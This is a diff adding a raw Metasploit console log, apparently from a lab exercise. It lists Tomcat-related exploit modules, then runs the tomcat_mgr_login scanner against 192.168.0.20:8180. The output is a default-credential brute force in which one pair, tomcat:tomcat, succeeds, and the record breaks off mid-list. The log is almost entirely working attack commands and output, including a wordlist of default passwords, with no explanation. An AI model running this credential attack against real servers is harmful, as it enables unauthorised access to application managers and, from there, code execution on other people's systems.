@@ -1,0 +1,442 @@
+[1m[34m[*][0m Spooling to file metasploit_session.txt...
+[4mmsf[0m [0m> sa[Kearch tomcat
+[0m
+Matching Modules
+================
+
+   #   Name                                                                       Disclosure Date  Rank       Check  Description
+   -   ----                                                                       ---------------  ----       -----  -----------
+   0   auxiliary/dos/http/apache_commons_fileupload_dos                           2014-02-06       normal     No     Apache Commons FileUpload and Apache [45mTomcat[0m DoS
+   1   exploit/multi/http/struts_dev_mode                                         2012-01-06       [32mexcellent[0m  Yes    Apache Struts 2 Developer Mode OGNL Execution
+   2   exploit/multi/http/struts2_namespace_ognl                                  2018-08-22       [32mexcellent[0m  Yes    Apache Struts 2 Namespace Redirect OGNL Injection
+   3     \_ target: Automatic detection                                           .                .          .      .
+   4     \_ target: Windows                                                       .                .          .      .
+   5     \_ target: Linux                                                         .                .          .      .
+   6   exploit/multi/http/struts_code_exec_classloader                            2014-03-06       manual     No     Apache Struts ClassLoader Manipulation Remote Code Execution
+   7     \_ target: Java                                                          .                .          .      .
+   8     \_ target: Linux                                                         .                .          .      .
+   9     \_ target: Windows                                                       .                .          .      .
+   10    \_ target: Windows / [45mTomcat[0m 6 & 7 and GlassFish 4 (Remote SMB Resource)  .                .          .      .
+   11  auxiliary/admin/http/[45mtomcat[0m_ghostcat                                       2020-02-20       normal     Yes    Apache [45mTomcat[0m AJP File Read
+   12  exploit/windows/http/[45mtomcat[0m_cgi_cmdlineargs                                2019-04-10       [32mexcellent[0m  Yes    Apache [45mTomcat[0m CGIServlet enableCmdLineArguments Vulnerability
+   13  exploit/multi/http/[45mtomcat[0m_mgr_deploy                                       2009-11-09       [32mexcellent[0m  Yes    Apache [45mTomcat[0m Manager Application Deployer Authenticated Code Execution
+   14    \_ target: Automatic                                                     .                .          .      .
+   15    \_ target: Java Universal                                                .                .          .      .
+   16    \_ target: Windows Universal                                             .                .          .      .
+   17    \_ target: Linux x86                                                     .                .          .      .
+   18  exploit/multi/http/[45mtomcat[0m_mgr_upload                                       2009-11-09       [32mexcellent[0m  Yes    Apache [45mTomcat[0m Manager Authenticated Upload Code Execution
+   19    \_ target: Java Universal                                                .                .          .      .
+   20    \_ target: Windows Universal                                             .                .          .      .
+   21    \_ target: Linux x86                                                     .                .          .      .
+   22  auxiliary/dos/http/apache_[45mtomcat[0m_transfer_encoding                         2010-07-09       normal     No     Apache [45mTomcat[0m Transfer-Encoding Information Disclosure and DoS
+   23  auxiliary/scanner/http/[45mtomcat[0m_enum                                         .                normal     No     Apache [45mTomcat[0m User Enumeration
+   24  exploit/linux/local/[45mtomcat[0m_rhel_based_temp_priv_esc                        2016-10-10       manual     Yes    Apache [45mTomcat[0m on RedHat Based Systems Insecure Temp Config Privilege Escalation
+   25  exploit/linux/local/[45mtomcat[0m_ubuntu_log_init_priv_esc                        2016-09-30       manual     Yes    Apache [45mTomcat[0m on Ubuntu Log Init Privilege Escalation
+   26  exploit/multi/http/atlassian_confluence_webwork_ognl_injection             2021-08-25       [32mexcellent[0m  Yes    Atlassian Confluence WebWork OGNL Injection
+   27    \_ target: Unix Command                                                  .                .          .      .
+   28    \_ target: Linux Dropper                                                 .                .          .      .
+   29    \_ target: Windows Command                                               .                .          .      .
+   30    \_ target: Windows Dropper                                               .                .          .      .
+   31    \_ target: PowerShell Stager                                             .                .          .      .
+   32  exploit/windows/http/cayin_xpost_sql_rce                                   2020-06-04       [32mexcellent[0m  Yes    Cayin xPost wayfinder_seqid SQLi to RCE
+   33  exploit/multi/http/cisco_dcnm_upload_2019                                  2019-06-26       [32mexcellent[0m  Yes    Cisco Data Center Network Manager Unauthenticated Remote Code Execution
+   34    \_ target: Automatic                                                     .                .          .      .
+   35    \_ target: Cisco DCNM 11.1(1)                                            .                .          .      .
+   36    \_ target: Cisco DCNM 11.0(1)                                            .                .          .      .
+   37    \_ target: Cisco DCNM 10.4(2)                                            .                .          .      .
+   38  exploit/linux/http/cisco_hyperflex_hx_data_platform_cmd_exec               2021-05-05       [32mexcellent[0m  Yes    Cisco HyperFlex HX Data Platform Command Execution
+   39    \_ target: Unix Command                                                  .                .          .      .
+   40    \_ target: Linux Dropper                                                 .                .          .      .
+   41  exploit/linux/http/cisco_hyperflex_file_upload_rce                         2021-05-05       [32mexcellent[0m  Yes    Cisco HyperFlex HX Data Platform unauthenticated file upload to RCE (CVE-2021-1499)
+   42    \_ target: Java Dropper                                                  .                .          .      .
+   43    \_ target: Linux Dropper                                                 .                .          .      .
+   44  exploit/linux/http/cpi_tararchive_upload                                   2019-05-15       [32mexcellent[0m  Yes    Cisco Prime Infrastructure Health Monitor TarArchive Directory Traversal Vulnerability
+   45  exploit/linux/http/cisco_prime_inf_rce                                     2018-10-04       [32mexcellent[0m  Yes    Cisco Prime Infrastructure Unauthenticated Remote Code Execution
+   46  post/multi/gather/[45mtomcat[0m_gather                                            .                normal     No     Gather [45mTomcat[0m Credentials
+   47  auxiliary/dos/http/hashcollision_dos                                       2011-12-28       normal     No     Hashtable Collisions
+   48  auxiliary/admin/http/ibm_drm_download                                      2020-04-21       normal     Yes    IBM Data Risk Manager Arbitrary File Download
+   49  exploit/multi/http/ivanti_epmm_rce_cve_2025_4427_4428                      2025-05-13       [32mexcellent[0m  Yes    Ivanti EPMM Authentication Bypass for Expression Language Remote Code Execution
+   50  exploit/linux/http/lucee_admin_imgprocess_file_write                       2021-01-15       [32mexcellent[0m  Yes    Lucee Administrator imgProcess.cfm Arbitrary File Write
+   51    \_ target: Unix Command                                                  .                .          .      .
+   52    \_ target: Linux Dropper                                                 .                .          .      .
+   53  exploit/linux/http/mobileiron_core_log4shell                               2021-12-12       [32mexcellent[0m  Yes    MobileIron Core Unauthenticated JNDI Injection RCE (via Log4Shell)
+   54    \_ AKA: Log4Shell                                                        .                .          .      .
+   55    \_ AKA: LogJam                                                           .                .          .      .
+   56  exploit/multi/http/zenworks_configuration_management_upload                2015-04-07       [32mexcellent[0m  Yes    Novell ZENworks Configuration Management Arbitrary File Upload
+   57  exploit/multi/http/primefaces_weak_encryption_rce                          2016-02-15       [32mexcellent[0m  Yes    Primefaces Remote Code Execution Exploit
+   58  exploit/multi/http/spring_framework_rce_spring4shell                       2022-03-31       manual     Yes    Spring Framework Class property RCE (Spring4Shell)
+   59    \_ target: Java                                                          .                .          .      .
+   60    \_ target: Linux                                                         .                .          .      .
+   61    \_ target: Windows                                                       .                .          .      .
+   62    \_ AKA: Spring4Shell                                                     .                .          .      .
+   63    \_ AKA: SpringShell                                                      .                .          .      .
+   64  auxiliary/admin/http/[45mtomcat[0m_administration                                 .                normal     No     [45mTomcat[0m Administration Tool Default Access
+   65  auxiliary/scanner/http/[45mtomcat[0m_mgr_login                                    .                normal     No     [45mTomcat[0m Application Manager Login Utility
+   66  exploit/multi/http/[45mtomcat[0m_partial_put_deserialization                      2025-03-10       [32mexcellent[0m  Yes    [45mTomcat[0m Partial PUT Java Deserialization
+   67    \_ target: Unix Command                                                  .                .          .      .
+   68    \_ target: Windows Command                                               .                .          .      .
+   69  exploit/multi/http/[45mtomcat[0m_jsp_upload_bypass                                2017-10-03       [32mexcellent[0m  Yes    [45mTomcat[0m RCE via JSP Upload Bypass
+   70    \_ target: Automatic                                                     .                .          .      .
+   71    \_ target: Java Windows                                                  .                .          .      .
+   72    \_ target: Java Linux                                                    .                .          .      .
+   73  auxiliary/admin/http/[45mtomcat[0m_utf8_traversal                                 2009-01-09       normal     No     [45mTomcat[0m UTF-8 Directory Traversal Vulnerability
+   74  auxiliary/admin/http/trendmicro_dlp_traversal                              2009-01-09       normal     No     TrendMicro Data Loss Prevention 5.5 Directory Traversal
+   75  post/windows/gather/enum_[45mtomcat[0m                                            .                normal     No     Windows Gather Apache [45mTomcat[0m Enumeration
+
+
+Interact with a module by name or index. For example [32minfo 75[0m, [32muse 75[0m or [32muse post/windows/gather/enum_tomcat[0m
+
+[4mmsf[0m [0m> use auxiliary/scanner/http/tomcat_mgr_login
+[0m[4mmsf[0m auxiliary([1m[31mscanner/http/tomcat_mgr_login[0m) [0m> info
+[0m
+       Name: Tomcat Application Manager Login Utility
+     Module: auxiliary/scanner/http/tomcat_mgr_login
+    License: Metasploit Framework License (BSD)
+       Rank: Normal
+
+Provided by:
+  MC <mc@metasploit.com>
+  Matteo Cantoni <goony@nothink.org>
+  jduck <jduck@metasploit.com>
+
+Check supported:
+  No
+
+Basic options:
+  Name              Current Setting                                         Required  Description
+  ----              ---------------                                         --------  -----------
+  ANONYMOUS_LOGIN   false                                                   yes       Attempt to login with a blank username and password
+  BLANK_PASSWORDS   false                                                   no        Try blank passwords for all users
+  BRUTEFORCE_SPEED  5                                                       yes       How fast to bruteforce, from 0 to 5
+  DB_ALL_CREDS      false                                                   no        Try each user/password couple stored in the current database
+  DB_ALL_PASS       false                                                   no        Add all passwords in the current database to the list
+  DB_ALL_USERS      false                                                   no        Add all users in the current database to the list
+  DB_SKIP_EXISTING  none                                                    no        Skip existing credentials stored in the current database (Accepted: none, user, user&realm)
+  PASSWORD                                                                  no        The HTTP password to specify for authentication
+  PASS_FILE         /usr/share/metasploit-framework/data/wordlists/tomcat_  no        File containing passwords, one per line
+                    mgr_default_pass.txt
+  Proxies                                                                   no        A proxy chain of format type:host:port[,type:host:port][...]. Supported proxies: socks4, socks5, soc
+                                                                                      ks5h, http, sapni
+  RHOSTS                                                                    yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basics/using-metasploit.ht
+                                                                                      ml
+  RPORT             8080                                                    yes       The target port (TCP)
+  SSL               false                                                   no        Negotiate SSL/TLS for outgoing connections
+  STOP_ON_SUCCESS   false                                                   yes       Stop guessing when a credential works for a host
+  TARGETURI         /manager/html                                           yes       URI for Manager login. Default is /manager/html
+  THREADS           1                                                       yes       The number of concurrent threads (max one per host)
+  USERNAME                                                                  no        The HTTP username to specify for authentication
+  USERPASS_FILE     /usr/share/metasploit-framework/data/wordlists/tomcat_  no        File containing users and passwords separated by space, one pair per line
+                    mgr_default_userpass.txt
+  USER_AS_PASS      false                                                   no        Try the username as the password for all users
+  USER_FILE         /usr/share/metasploit-framework/data/wordlists/tomcat_  no        File containing users, one per line
+                    mgr_default_users.txt
+  VERBOSE           true                                                    yes       Whether to print output for all attempts
+  VHOST                                                                     no        HTTP server virtual host
+
+Description:
+  This module simply attempts to login to a Tomcat Application Manager instance using a specific user/pass.
+
+References:
+  https://nvd.nist.gov/vuln/detail/CVE-2009-3843
+  OSVDB (60317)
+  http://www.securityfocus.com/bid/37086
+  https://nvd.nist.gov/vuln/detail/CVE-2009-4189
+  OSVDB (60670)
+  https://web.archive.org/web/20091129092955/http://www.harmonysecurity.com/blog/2009/11/hp-operations-manager-backdoor-account.html
+  http://www.zerodayinitiative.com/advisories/ZDI-09-085
+  https://nvd.nist.gov/vuln/detail/CVE-2009-4188
+  http://www.securityfocus.com/bid/38084
+  https://nvd.nist.gov/vuln/detail/CVE-2010-0557
+  http://www-01.ibm.com/support/docview.wss?uid=swg21419179
+  https://nvd.nist.gov/vuln/detail/CVE-2010-4094
+  http://www.zerodayinitiative.com/advisories/ZDI-10-214
+  https://nvd.nist.gov/vuln/detail/CVE-2009-3548
+  OSVDB (60176)
+  http://www.securityfocus.com/bid/36954
+  https://tomcat.apache.org/
+  https://nvd.nist.gov/vuln/detail/CVE-1999-0502
+
+
+View the full module info with the [32minfo -d[0m command.
+
+[4mmsf[0m auxiliary([1m[31mscanner/http/tomcat_mgr_login[0m) [0m> set RHOSTS 192.168.0.20
+[0mRHOSTS => 192.168.0.20
+[4mmsf[0m auxiliary([1m[31mscanner/http/tomcat_mgr_login[0m) [0m> set RPORT 8180
+[0mRPORT => 8180
+[4mmsf[0m auxiliary([1m[31mscanner/http/tomcat_mgr_login[0m) [0m> exploit
+[0m[1m[33m[!][0m No active DB -- Credential data will not be saved!
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: admin:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: manager:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role1:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: role:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: root:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: tomcat:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: tomcat:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: tomcat:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: tomcat:root (Incorrect)
+[1m[32m[+][0m 192.168.0.20:8180 - Login Successful: tomcat:tomcat
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: both:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: QCC:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:j2deployer (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:OvW*busr1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:kdsxc (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:owaspba (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:ADMIN (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: j2deployer:xampp (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:admin (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:manager (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:role1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:root (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:tomcat (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:s3cret (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:vagrant (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:QLogic66 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:password (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:Password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:changethis (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:r00t (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:toor (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:password1 (Incorrect)
+[1m[31m[-][0m 192.168.0.20:8180 - LOGIN FAILED: ovwebusr:j2deployer (Incorrect)
